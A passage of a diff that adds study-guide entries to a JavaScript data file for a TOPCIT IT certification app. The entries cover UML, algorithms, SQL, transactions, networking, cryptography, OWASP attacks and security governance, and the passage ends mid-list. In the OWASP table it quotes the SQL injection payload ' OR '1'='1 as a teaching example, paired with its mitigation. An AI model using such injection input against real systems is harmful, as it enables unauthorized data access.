+        tags: ["UML", "Use Case", "Class Diagram", "Sequence", "Singleton", "Factory", "Observer", "Strategy", "MVC"],
+        contentHTML: `
+          <div class="space-y-4 text-sm leading-relaxed">
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-3">
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-blue-600 dark:text-blue-400 mb-1">Structural UML Diagrams (Static)</h4>
+                <ul class="list-disc pl-4 space-y-1 text-xs">
+                  <li><strong>Class Diagram:</strong> Classes, attributes, methods, and relationships (<em>Association, Aggregation ◇, Composition ◆, Generalization/Inheritance △</em>).</li>
+                  <li><strong>Component & Deployment Diagrams:</strong> Physical software modules and hardware nodes.</li>
+                </ul>
+              </div>
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-purple-600 dark:text-purple-400 mb-1">Behavioral UML Diagrams (Dynamic)</h4>
+                <ul class="list-disc pl-4 space-y-1 text-xs">
+                  <li><strong>Use Case Diagram:</strong> Actors, system boundary, <code>&lt;&lt;include&gt;&gt;</code> (mandatory sub-flow) vs <code>&lt;&lt;extend&gt;&gt;</code> (optional conditional flow).</li>
+                  <li><strong>Sequence Diagram:</strong> Time-ordered message passing across lifelines.</li>
+                  <li><strong>Activity & State Machine:</strong> Workflows/swimlanes vs object state transitions.</li>
+                </ul>
+              </div>
+            </div>
+            <h4 class="font-bold text-xs uppercase tracking-wider text-slate-500 pt-1">Essential Gang of Four (GoF) Design Patterns</h4>
+            <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-2.5 text-xs">
+              <div class="p-3 rounded-xl border border-slate-200 dark:border-slate-700">
+                <span class="font-bold text-emerald-600 dark:text-emerald-400">Singleton (Creational)</span>
+                <p class="mt-1">Ensures only <strong>one instance</strong> of a class exists globally (e.g., DB connection pool, Logger).</p>
+              </div>
+              <div class="p-3 rounded-xl border border-slate-200 dark:border-slate-700">
+                <span class="font-bold text-emerald-600 dark:text-emerald-400">Factory Method (Creational)</span>
+                <p class="mt-1">Delegates object instantiation to subclasses without exposing creation logic to the client.</p>
+              </div>
+              <div class="p-3 rounded-xl border border-slate-200 dark:border-slate-700">
+                <span class="font-bold text-blue-600 dark:text-blue-400">Adapter & Facade (Structural)</span>
+                <p class="mt-1"><strong>Adapter</strong> converts incompatible interfaces; <strong>Facade</strong> provides a simplified unified interface to a complex subsystem.</p>
+              </div>
+              <div class="p-3 rounded-xl border border-slate-200 dark:border-slate-700">
+                <span class="font-bold text-amber-600 dark:text-amber-400">Observer (Behavioral)</span>
+                <p class="mt-1">One-to-many dependency: when Subject state changes, all subscribed Observers are notified automatically.</p>
+              </div>
+              <div class="p-3 rounded-xl border border-slate-200 dark:border-slate-700">
+                <span class="font-bold text-amber-600 dark:text-amber-400">Strategy (Behavioral)</span>
+                <p class="mt-1">Encapsulates interchangeable algorithms (e.g., payment or sorting strategies) selectable at runtime.</p>
+              </div>
+              <div class="p-3 rounded-xl border border-slate-200 dark:border-slate-700">
+                <span class="font-bold text-purple-600 dark:text-purple-400">MVC Architecture</span>
+                <p class="mt-1">Separates <strong>Model</strong> (data/logic), <strong>View</strong> (UI), and <strong>Controller</strong> (request routing).</p>
+              </div>
+            </div>
+            <div class="p-3.5 rounded-xl bg-amber-50 dark:bg-amber-950/40 border border-amber-200 dark:border-amber-800/70 text-amber-900 dark:text-amber-200 text-xs">
+              <strong>TOPCIT Trap Alert: Aggregation vs. Composition</strong> — In UML Class Diagrams, <strong>Composition (filled diamond ◆)</strong> implies strong lifecycle ownership (if Parent is deleted, Child is destroyed, e.g., Order & OrderItem). <strong>Aggregation (hollow diamond ◇)</strong> implies weak "has-a" sharing (Child survives Parent deletion, e.g., Department & Professor).
+            </div>
+          </div>
+        `
+      },
+      {
+        id: "SD-3",
+        domain: "SD",
+        domainName: "Domain 1: Software Development",
+        title: "1.3 Data Structures & Algorithm Complexity (Big-O)",
+        subtitle: "Time/Space Complexity, Sorting, Trees, Graphs, Hash Tables & Dynamic Programming",
+        tags: ["Big-O", "Sorting", "Binary Search", "Tree", "Graph", "BFS", "DFS", "Dijkstra", "Hash Table", "Dynamic Programming"],
+        contentHTML: `
+          <div class="space-y-4 text-sm leading-relaxed">
+            <p><strong>Asymptotic Complexity (Big-O)</strong> measures worst-case growth rate: <code>O(1) &lt; O(log n) &lt; O(n) &lt; O(n log n) &lt; O(n²) &lt; O(2ⁿ) &lt; O(n!)</code>.</p>
+            <div class="overflow-x-auto">
+              <table class="w-full text-left border-collapse rounded-xl overflow-hidden border border-slate-200 dark:border-slate-700 text-xs">
+                <thead class="bg-slate-100 dark:bg-slate-800 font-bold">
+                  <tr>
+                    <th class="p-2.5 border-b dark:border-slate-700">Algorithm / Structure</th>
+                    <th class="p-2.5 border-b dark:border-slate-700">Average Time</th>
+                    <th class="p-2.5 border-b dark:border-slate-700">Worst Time</th>
+                    <th class="p-2.5 border-b dark:border-slate-700">Key TOPCIT Property</th>
+                  </tr>
+                </thead>
+                <tbody class="divide-y divide-slate-200 dark:divide-slate-800 font-mono">
+                  <tr><td class="p-2.5 font-sans font-semibold">Binary Search</td><td class="p-2.5">O(log n)</td><td class="p-2.5">O(log n)</td><td class="p-2.5 font-sans">Requires <strong>sorted</strong> random-access array.</td></tr>
+                  <tr><td class="p-2.5 font-sans font-semibold">Quick Sort</td><td class="p-2.5">O(n log n)</td><td class="p-2.5 text-rose-500">O(n²)</td><td class="p-2.5 font-sans">In-place, unstable; O(n²) on already-sorted input with bad pivot.</td></tr>
+                  <tr><td class="p-2.5 font-sans font-semibold">Merge Sort</td><td class="p-2.5">O(n log n)</td><td class="p-2.5 text-emerald-500">O(n log n)</td><td class="p-2.5 font-sans">Stable sort, requires O(n) extra space.</td></tr>
+                  <tr><td class="p-2.5 font-sans font-semibold">Hash Table Lookup</td><td class="p-2.5">O(1)</td><td class="p-2.5">O(n)</td><td class="p-2.5 font-sans">Collisions handled via Chaining or Open Addressing.</td></tr>
+                  <tr><td class="p-2.5 font-sans font-semibold">Balanced BST (AVL/RB)</td><td class="p-2.5">O(log n)</td><td class="p-2.5">O(log n)</td><td class="p-2.5 font-sans">In-order traversal yields sorted elements.</td></tr>
+                </tbody>
+              </table>
+            </div>
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-3 text-xs">
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold mb-1">Graph Traversal & Shortest Path</h4>
+                <ul class="list-disc pl-4 space-y-1">
+                  <li><strong>BFS (Breadth-First Search):</strong> Uses a <strong>Queue</strong>; finds shortest path in <em>unweighted</em> graphs.</li>
+                  <li><strong>DFS (Depth-First Search):</strong> Uses a <strong>Stack</strong> (or recursion); used for cycle detection & topological sort.</li>
+                  <li><strong>Dijkstra's Algorithm:</strong> Shortest path in weighted graphs with <em>non-negative</em> edge weights.</li>
+                </ul>
+              </div>
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold mb-1">Algorithm Paradigms</h4>
+                <ul class="list-disc pl-4 space-y-1">
+                  <li><strong>Dynamic Programming (DP):</strong> Overlapping subproblems + optimal substructure (Memoization / Tabulation).</li>
+                  <li><strong>Greedy Algorithm:</strong> Locally optimal choice at each step (e.g., Kruskal/Prim MST, Huffman coding).</li>
+                </ul>
+              </div>
+            </div>
+          </div>
+        `
+      },
+      {
+        id: "SD-4",
+        domain: "SD",
+        domainName: "Domain 1: Software Development",
+        title: "1.4 OOP Principles, Concurrency, REST APIs & Software Testing",
+        subtitle: "SOLID, Coupling/Cohesion, Deadlocks, HTTP Methods & White-Box/Black-Box Testing",
+        tags: ["OOP", "SOLID", "Coupling", "Cohesion", "REST", "HTTP", "White-box", "Black-box", "Testing", "Thread"],
+        contentHTML: `
+          <div class="space-y-4 text-sm leading-relaxed">
+            <p><strong>High Cohesion & Low Coupling:</strong> Good modular design maximizes internal module focus (<strong>High Cohesion</strong>—Functional cohesion is best) and minimizes inter-module dependency (<strong>Low Coupling</strong>—Data coupling is best; Content/Common coupling is worst).</p>
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-3 text-xs">
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-blue-600 dark:text-blue-400 mb-1">RESTful API & HTTP Semantics</h4>
+                <ul class="list-disc pl-4 space-y-1">
+                  <li><code>GET</code>: Read (Safe & Idempotent)</li>
+                  <li><code>POST</code>: Create new resource (Not idempotent)</li>
+                  <li><code>PUT</code>: Full replacement (Idempotent)</li>
+                  <li><code>PATCH</code>: Partial update</li>
+                  <li><code>DELETE</code>: Remove resource (Idempotent)</li>
+                  <li>Status Codes: <code>200 OK</code>, <code>201 Created</code>, <code>400 Bad Request</code>, <code>401 Unauthorized</code>, <code>403 Forbidden</code>, <code>404 Not Found</code>, <code>500 Server Error</code>.</li>
+                </ul>
+              </div>
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-emerald-600 dark:text-emerald-400 mb-1">Software Testing Techniques</h4>
+                <ul class="list-disc pl-4 space-y-1">
+                  <li><strong>V-Model Levels:</strong> Unit Test → Integration Test → System Test → Acceptance Test (UAT).</li>
+                  <li><strong>Black-Box (Specification-based):</strong> Equivalence Partitioning, Boundary Value Analysis (BVA), Decision Table.</li>
+                  <li><strong>White-Box (Structure-based):</strong> Statement Coverage, Branch/Decision Coverage, Condition Coverage, Path Coverage.</li>
+                </ul>
+              </div>
+            </div>
+            <div class="p-3.5 rounded-xl bg-amber-50 dark:bg-amber-950/40 border border-amber-200 dark:border-amber-800/70 text-amber-900 dark:text-amber-200 text-xs">
+              <strong>TOPCIT Trap Alert: 401 vs 403 HTTP Codes</strong> — <code>401 Unauthorized</code> means the user is <em>unauthenticated</em> (missing or invalid login/token). <code>403 Forbidden</code> means the server knows who the user is, but they lack <em>authorization/permissions</em> for that resource.
+            </div>
+          </div>
+        `
+      },
+
+      // -------------------- DOMAIN 2: DATABASE MANAGEMENT & DATA SCIENCE --------------------
+      {
+        id: "DB-1",
+        domain: "DB",
+        domainName: "Domain 2: Database Management & Data Science",
+        title: "2.1 Relational Modeling, ERD & Normalization (1NF–BCNF)",
+        subtitle: "Keys, Integrity Constraints, Functional Dependencies & Anomaly Elimination",
+        tags: ["ERD", "Normalization", "1NF", "2NF", "3NF", "BCNF", "Primary Key", "Foreign Key", "Anomaly"],
+        contentHTML: `
+          <div class="space-y-4 text-sm leading-relaxed">
+            <p><strong>Database Anomalies</strong> (Insertion, Update, Deletion anomalies) occur due to redundant data and improper functional dependencies. Normalization eliminates anomalies step-by-step:</p>
+            <div class="overflow-x-auto">
+              <table class="w-full text-left border-collapse rounded-xl overflow-hidden border border-slate-200 dark:border-slate-700 text-xs">
+                <thead class="bg-slate-100 dark:bg-slate-800 font-bold">
+                  <tr>
+                    <th class="p-2.5 border-b dark:border-slate-700">Normal Form</th>
+                    <th class="p-2.5 border-b dark:border-slate-700">Rule / Condition</th>
+                    <th class="p-2.5 border-b dark:border-slate-700">What It Eliminates</th>
+                  </tr>
+                </thead>
+                <tbody class="divide-y divide-slate-200 dark:divide-slate-800">
+                  <tr><td class="p-2.5 font-bold">1NF</td><td class="p-2.5">All attribute domains contain only <strong>atomic (indivisible)</strong> values; no repeating groups.</td><td class="p-2.5">Multi-valued attributes / nested arrays.</td></tr>
+                  <tr><td class="p-2.5 font-bold">2NF</td><td class="p-2.5">In 1NF + every non-prime attribute is <strong>fully functionally dependent</strong> on the entire Primary Key.</td><td class="p-2.5"><strong>Partial Dependency</strong> (only occurs with composite PKs).</td></tr>
+                  <tr><td class="p-2.5 font-bold">3NF</td><td class="p-2.5">In 2NF + no non-prime attribute depends on another non-prime attribute (<code>A → B → C</code>).</td><td class="p-2.5"><strong>Transitive Dependency</strong>.</td></tr>
+                  <tr><td class="p-2.5 font-bold">BCNF</td><td class="p-2.5">In 3NF + for every non-trivial dependency <code>X → Y</code>, <strong>X must be a Super Key</strong>.</td><td class="p-2.5">Anomalies where a non-superkey determinant determines part of a candidate key.</td></tr>
+                </tbody>
+              </table>
+            </div>
+            <p class="text-xs text-slate-600 dark:text-slate-400">
+              <strong>Denormalization:</strong> Deliberately introducing controlled redundancy (e.g., storing precomputed totals or merging tables) in read-heavy analytical systems to reduce expensive <code>JOIN</code> operations.
+            </p>
+          </div>
+        `
+      },
+      {
+        id: "DB-2",
+        domain: "DB",
+        domainName: "Domain 2: Database Management & Data Science",
+        title: "2.2 SQL Mastery: Joins, Subqueries, Window Functions & Indexes",
+        subtitle: "Execution Order, Query Optimization, B+ Tree Indexes & Views/Triggers",
+        tags: ["SQL", "JOIN", "GROUP BY", "HAVING", "Window Function", "Index", "B+ Tree", "Subquery"],
+        contentHTML: `
+          <div class="space-y-4 text-sm leading-relaxed">
+            <div class="p-3.5 rounded-xl bg-slate-900 text-slate-100 font-mono text-xs overflow-x-auto">
+              <div class="text-slate-400 mb-1">-- SQL Logical Execution Order (Crucial for TOPCIT SQL questions!)</div>
+              <div>1. FROM / JOIN  →  2. WHERE  →  3. GROUP BY  →  4. HAVING  →  5. SELECT  →  6. DISTINCT  →  7. ORDER BY  →  8. LIMIT</div>
+            </div>
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-3 text-xs">
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-purple-600 dark:text-purple-400 mb-1">SQL Sub-languages</h4>
+                <ul class="list-disc pl-4 space-y-1">
+                  <li><strong>DDL:</strong> <code>CREATE, ALTER, DROP, TRUNCATE</code> (Auto-commits!)</li>
+                  <li><strong>DML:</strong> <code>SELECT, INSERT, UPDATE, DELETE</code></li>
+                  <li><strong>DCL:</strong> <code>GRANT, REVOKE</code></li>
+                  <li><strong>TCL:</strong> <code>COMMIT, ROLLBACK, SAVEPOINT</code></li>
+                </ul>
+              </div>
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-blue-600 dark:text-blue-400 mb-1">Index Optimization (B+ Tree)</h4>
+                <ul class="list-disc pl-4 space-y-1">
+                  <li>Speeds up <code>SELECT</code>, <code>WHERE</code>, <code>JOIN</code>, and <code>ORDER BY</code>, but slows down <code>INSERT/UPDATE/DELETE</code>.</li>
+                  <li><strong>Index Suppression Traps:</strong> Applying functions on indexed columns (<code>WHERE YEAR(created_at) = 2026</code>) or leading wildcards (<code>LIKE '%abc'</code>) disables index usage!</li>
+                </ul>
+              </div>
+            </div>
+            <div class="p-3.5 rounded-xl bg-amber-50 dark:bg-amber-950/40 border border-amber-200 dark:border-amber-800/70 text-amber-900 dark:text-amber-200 text-xs">
+              <strong>TOPCIT Trap Alert: DELETE vs TRUNCATE vs DROP</strong> — <code>DELETE</code> is DML (row-by-row, fires triggers, can be rolled back). <code>TRUNCATE</code> is DDL (deallocates pages immediately, resets identity, cannot be rolled back in most DBMS). <code>DROP</code> removes both data and table schema.
+            </div>
+          </div>
+        `
+      },
+      {
+        id: "DB-3",
+        domain: "DB",
+        domainName: "Domain 2: Database Management & Data Science",
+        title: "2.3 Transaction Management, ACID, Concurrency & Recovery",
+        subtitle: "Isolation Levels, Dirty/Non-Repeatable/Phantom Reads, 2PL & WAL Recovery",
+        tags: ["ACID", "Transaction", "Isolation", "Dirty Read", "Phantom Read", "Deadlock", "2PL", "WAL"],
+        contentHTML: `
+          <div class="space-y-4 text-sm leading-relaxed">
+            <p><strong>ACID Properties:</strong> <strong>A</strong>tomicity (all-or-nothing), <strong>C</strong>onsistency (preserves DB invariants), <strong>I</strong>solation (concurrent transactions don't interfere), <strong>D</strong>urability (committed changes survive crashes via Write-Ahead Logging / WAL).</p>
+            <div class="overflow-x-auto">
+              <table class="w-full text-left border-collapse rounded-xl overflow-hidden border border-slate-200 dark:border-slate-700 text-xs">
+                <thead class="bg-slate-100 dark:bg-slate-800 font-bold">
+                  <tr>
+                    <th class="p-2.5 border-b dark:border-slate-700">Isolation Level</th>
+                    <th class="p-2.5 border-b dark:border-slate-700">Dirty Read</th>
+                    <th class="p-2.5 border-b dark:border-slate-700">Non-Repeatable Read</th>
+                    <th class="p-2.5 border-b dark:border-slate-700">Phantom Read</th>
+                  </tr>
+                </thead>
+                <tbody class="divide-y divide-slate-200 dark:divide-slate-800">
+                  <tr><td class="p-2.5 font-semibold">READ UNCOMMITTED</td><td class="p-2.5 text-rose-500">Possible</td><td class="p-2.5 text-rose-500">Possible</td><td class="p-2.5 text-rose-500">Possible</td></tr>
+                  <tr><td class="p-2.5 font-semibold">READ COMMITTED</td><td class="p-2.5 text-emerald-500">Prevented</td><td class="p-2.5 text-rose-500">Possible</td><td class="p-2.5 text-rose-500">Possible</td></tr>
+                  <tr><td class="p-2.5 font-semibold">REPEATABLE READ</td><td class="p-2.5 text-emerald-500">Prevented</td><td class="p-2.5 text-emerald-500">Prevented</td><td class="p-2.5 text-rose-500">Possible (Standard SQL)</td></tr>
+                  <tr><td class="p-2.5 font-semibold">SERIALIZABLE</td><td class="p-2.5 text-emerald-500">Prevented</td><td class="p-2.5 text-emerald-500">Prevented</td><td class="p-2.5 text-emerald-500">Prevented</td></tr>
+                </tbody>
+              </table>
+            </div>
+            <p class="text-xs text-slate-600 dark:text-slate-400">
+              <strong>WAL (Write-Ahead Logging) Recovery:</strong> Log records must be flushed to disk <em>before</em> data pages are updated. After a crash: <strong>REDO</strong> committed transactions not yet written to disk; <strong>UNDO</strong> uncommitted transactions.
+            </p>
+          </div>
+        `
+      },
+      {
+        id: "DB-4",
+        domain: "DB",
+        domainName: "Domain 2: Database Management & Data Science",
+        title: "2.4 NoSQL, Big Data, Data Warehousing (OLAP) & AI/ML Basics",
+        subtitle: "CAP Theorem, BASE, Star/Snowflake Schema, ETL vs ELT & Supervised/Unsupervised Learning",
+        tags: ["NoSQL", "CAP Theorem", "OLTP", "OLAP", "Data Warehouse", "ETL", "Machine Learning", "Overfitting"],
+        contentHTML: `
+          <div class="space-y-4 text-sm leading-relaxed">
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-3 text-xs">
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-purple-600 dark:text-purple-400 mb-1">CAP Theorem & NoSQL</h4>
+                <p class="mb-1.5">A distributed system can guarantee at most 2 of 3 during a network partition: <strong>C</strong>onsistency, <strong>A</strong>vailability, <strong>P</strong>artition Tolerance (CP vs AP).</p>
+                <ul class="list-disc pl-4 space-y-1">
+                  <li><strong>Key-Value:</strong> Redis, DynamoDB (caching, sessions)</li>
+                  <li><strong>Document:</strong> MongoDB (flexible JSON/BSON schemas)</li>
+                  <li><strong>Column-Family:</strong> Cassandra, HBase (high-write time-series)</li>
+                  <li><strong>Graph:</strong> Neo4j (fraud rings, social networks)</li>
+                </ul>
+              </div>
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-blue-600 dark:text-blue-400 mb-1">OLTP vs OLAP & Data Warehouse</h4>
+                <ul class="list-disc pl-4 space-y-1">
+                  <li><strong>OLTP:</strong> Day-to-day operations, normalized (3NF), fast short writes/reads.</li>
+                  <li><strong>OLAP:</strong> Business intelligence analytics, historical data, <strong>Star Schema</strong> (central Fact table + denormalized Dimension tables).</li>
+                  <li><strong>Machine Learning Metrics:</strong> Precision = <code>TP/(TP+FP)</code>, Recall = <code>TP/(TP+FN)</code>, F1-Score = harmonic mean. Prevent <strong>Overfitting</strong> via Regularization (L1/L2), Dropout, Cross-Validation.</li>
+                </ul>
+              </div>
+            </div>
+          </div>
+        `
+      },
+
+      // -------------------- DOMAIN 3: NETWORK & INFORMATION SECURITY --------------------
+      {
+        id: "SEC-1",
+        domain: "SEC",
+        domainName: "Domain 3: Network & Information Security",
+        title: "3.1 Network Architecture, OSI/TCP-IP, Subnetting & Core Protocols",
+        subtitle: "7 Layers, TCP 3-Way Handshake, CIDR Subnetting, DNS, DHCP & TLS",
+        tags: ["OSI", "TCP/IP", "Subnetting", "CIDR", "TCP", "UDP", "DNS", "DHCP", "ARP", "HTTP"],
+        contentHTML: `
+          <div class="space-y-4 text-sm leading-relaxed">
+            <div class="overflow-x-auto">
+              <table class="w-full text-left border-collapse rounded-xl overflow-hidden border border-slate-200 dark:border-slate-700 text-xs">
+                <thead class="bg-slate-100 dark:bg-slate-800 font-bold">
+                  <tr>
+                    <th class="p-2.5 border-b dark:border-slate-700">OSI Layer</th>
+                    <th class="p-2.5 border-b dark:border-slate-700">PDU</th>
+                    <th class="p-2.5 border-b dark:border-slate-700">Protocols & Devices</th>
+                  </tr>
+                </thead>
+                <tbody class="divide-y divide-slate-200 dark:divide-slate-800">
+                  <tr><td class="p-2.5 font-semibold">7. Application</td><td class="p-2.5 font-mono">Data</td><td class="p-2.5">HTTP/HTTPS (80/443), DNS (53), SMTP (25), SSH (22), DHCP (67/68)</td></tr>
+                  <tr><td class="p-2.5 font-semibold">6. Presentation</td><td class="p-2.5 font-mono">Data</td><td class="p-2.5">TLS/SSL Encryption, JPEG, UTF-8 encoding, Compression</td></tr>
+                  <tr><td class="p-2.5 font-semibold">5. Session</td><td class="p-2.5 font-mono">Data</td><td class="p-2.5">NetBIOS, RPC, Session establishment & checkpointing</td></tr>
+                  <tr><td class="p-2.5 font-semibold">4. Transport</td><td class="p-2.5 font-mono">Segment / Datagram</td><td class="p-2.5"><strong>TCP</strong> (reliable, 3-way handshake SYN → SYN-ACK → ACK), <strong>UDP</strong> (connectionless, low latency)</td></tr>
+                  <tr><td class="p-2.5 font-semibold">3. Network</td><td class="p-2.5 font-mono">Packet</td><td class="p-2.5">IPv4/IPv6, ICMP (ping), ARP, OSPF/BGP, <strong>Router / L3 Switch</strong></td></tr>
+                  <tr><td class="p-2.5 font-semibold">2. Data Link</td><td class="p-2.5 font-mono">Frame</td><td class="p-2.5">Ethernet (MAC Address), VLAN (802.1Q), <strong>L2 Switch / Bridge</strong></td></tr>
+                  <tr><td class="p-2.5 font-semibold">1. Physical</td><td class="p-2.5 font-mono">Bit</td><td class="p-2.5">Fiber optics, UTP cables, Hub, Repeater</td></tr>
+                </tbody>
+              </table>
+            </div>
+            <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700 text-xs">
+              <strong>IPv4 CIDR Subnetting Formula:</strong> Given prefix <code>/n</code>, host bits <code>h = 32 - n</code>. Total IP addresses = <code>2ʰ</code>; <strong>Usable Hosts = <code>2ʰ - 2</code></strong> (subtract Network Address and Broadcast Address). Example: <code>/26</code> → <code>h = 6</code> → 64 total IPs, <strong>62 usable hosts</strong>, subnet mask <code>255.255.255.192</code>.
+            </div>
+          </div>
+        `
+      },
+      {
+        id: "SEC-2",
+        domain: "SEC",
+        domainName: "Domain 3: Network & Information Security",
+        title: "3.2 Cryptography, Digital Signatures, PKI & Modern Auth (OAuth2 / JWT)",
+        subtitle: "Symmetric vs Asymmetric Encryption, Hashing, Hybrid TLS & Token Security",
+        tags: ["Cryptography", "AES", "RSA", "ECC", "SHA-256", "Digital Signature", "PKI", "OAuth", "JWT"],
+        contentHTML: `
+          <div class="space-y-4 text-sm leading-relaxed">
+            <div class="grid grid-cols-1 md:grid-cols-3 gap-3 text-xs">
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-rose-600 dark:text-rose-400 mb-1">Symmetric Encryption</h4>
+                <p>Same secret key encrypts & decrypts. Very fast for bulk data, but hard key distribution.</p>
+                <p class="mt-1 font-mono text-slate-500">Examples: AES-128/256, ChaCha20</p>
+              </div>
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-blue-600 dark:text-blue-400 mb-1">Asymmetric (Public-Key)</h4>
+                <p>Public Key + Private Key pair. Solves key exchange & enables digital signatures.</p>
+                <p class="mt-1 font-mono text-slate-500">Examples: RSA, ECC, Diffie-Hellman</p>
+              </div>
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-emerald-600 dark:text-emerald-400 mb-1">Cryptographic Hash</h4>
+                <p>One-way fixed-length digest. Guarantees <strong>Integrity</strong> (not confidentiality!). Passwords need <strong>Salt + bcrypt/Argon2</strong>.</p>
+                <p class="mt-1 font-mono text-slate-500">Examples: SHA-256, SHA-3</p>
+              </div>
+            </div>
+            <div class="p-3.5 rounded-xl bg-amber-50 dark:bg-amber-950/40 border border-amber-200 dark:border-amber-800/70 text-amber-900 dark:text-amber-200 text-xs">
+              <strong>TOPCIT Trap Alert: Encryption vs. Digital Signature Key Usage</strong>
+              <ul class="list-disc pl-4 mt-1 space-y-0.5">
+                <li><strong>Confidentiality (Asymmetric Encryption):</strong> Encrypt with <strong>Recipient's Public Key</strong> → Decrypt with <strong>Recipient's Private Key</strong>.</li>
+                <li><strong>Authentication & Non-Repudiation (Digital Signature):</strong> Sign hash with <strong>Sender's Private Key</strong> → Verify with <strong>Sender's Public Key</strong>.</li>
+              </ul>
+            </div>
+          </div>
+        `
+      },
+      {
+        id: "SEC-3",
+        domain: "SEC",
+        domainName: "Domain 3: Network & Information Security",
+        title: "3.3 Application & Network Attacks (OWASP Top 10) & Defenses",
+        subtitle: "SQL Injection, XSS, CSRF, SSRF, DDoS, Ransomware, WAF, IDS/IPS & Zero Trust",
+        tags: ["OWASP", "SQL Injection", "XSS", "CSRF", "DDoS", "Firewall", "IDS", "IPS", "VPN", "Zero Trust"],
+        contentHTML: `
+          <div class="space-y-4 text-sm leading-relaxed">
+            <div class="overflow-x-auto">
+              <table class="w-full text-left border-collapse rounded-xl overflow-hidden border border-slate-200 dark:border-slate-700 text-xs">
+                <thead class="bg-slate-100 dark:bg-slate-800 font-bold">
+                  <tr>
+                    <th class="p-2.5 border-b dark:border-slate-700">Attack / Vulnerability</th>
+                    <th class="p-2.5 border-b dark:border-slate-700">Mechanism</th>
+                    <th class="p-2.5 border-b dark:border-slate-700">Primary Mitigation</th>
+                  </tr>
+                </thead>
+                <tbody class="divide-y divide-slate-200 dark:divide-slate-800">
+                  <tr><td class="p-2.5 font-bold">SQL Injection (SQLi)</td><td class="p-2.5">Malicious SQL payload alters backend query logic (e.g., <code>' OR '1'='1</code>).</td><td class="p-2.5"><strong>Parameterized Queries / Prepared Statements</strong>.</td></tr>
+                  <tr><td class="p-2.5 font-bold">Cross-Site Scripting (XSS)</td><td class="p-2.5">Injects malicious JavaScript into victim's browser (Stored, Reflected, DOM).</td><td class="p-2.5">Context-aware <strong>Output Encoding/Escaping</strong>, CSP, <code>HttpOnly</code> cookies.</td></tr>
+                  <tr><td class="p-2.5 font-bold">CSRF</td><td class="p-2.5">Tricks authenticated victim browser into sending forged state-changing requests.</td><td class="p-2.5"><strong>Anti-CSRF Tokens</strong>, <code>SameSite=Strict/Lax</code> cookies.</td></tr>
+                  <tr><td class="p-2.5 font-bold">Zero Trust Architecture</td><td class="p-2.5">Replaces implicit perimeter trust ("castle-and-moat") with continuous verification.</td><td class="p-2.5">"Never trust, always verify", least privilege, micro-segmentation.</td></tr>
+                </tbody>
+              </table>
+            </div>
+            <p class="text-xs text-slate-600 dark:text-slate-400">
+              <strong>IDS vs IPS vs WAF:</strong> <strong>IDS</strong> passively detects & alerts on suspicious traffic (out-of-band); <strong>IPS</strong> sits inline and actively blocks malicious packets; <strong>WAF</strong> inspects Layer 7 HTTP/HTTPS traffic for SQLi/XSS.
+            </p>
+          </div>
+        `
+      },
+      {
+        id: "SEC-4",
+        domain: "SEC",
+        domainName: "Domain 3: Network & Information Security",
+        title: "3.4 Security Governance, Risk Management & Privacy Compliance",
+        subtitle: "CIA Triad, Quantitative Risk (SLE/ALE), ISO/IEC 27001 & Data Privacy Principles",
+        tags: ["CIA Triad", "Risk Management", "ALE", "SLE", "ISO 27001", "GDPR", "Privacy", "Disaster Recovery"],
+        contentHTML: `
+          <div class="space-y-4 text-sm leading-relaxed">
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-3 text-xs">
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-rose-600 dark:text-rose-400 mb-1">Quantitative Risk & BCP Formulas</h4>
+                <ul class="list-disc pl-4 space-y-1">
+                  <li><code>SLE (Single Loss Expectancy) = Asset Value × Exposure Factor (EF)</code></li>
+                  <li><code>ALE (Annualized Loss Expectancy) = SLE × ARO (Annual Rate of Occurrence)</code></li>
+                  <li><strong>RPO (Recovery Point Objective):</strong> Max tolerable data loss measured in time (determines backup frequency).</li>
+                  <li><strong>RTO (Recovery Time Objective):</strong> Max tolerable system downtime after a disaster.</li>
+                </ul>
+              </div>
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-blue-600 dark:text-blue-400 mb-1">ISMS & Privacy Frameworks</h4>
+                <ul class="list-disc pl-4 space-y-1">
+                  <li><strong>ISO/IEC 27001:</strong> International standard for Information Security Management Systems (ISMS) using PDCA cycle.</li>
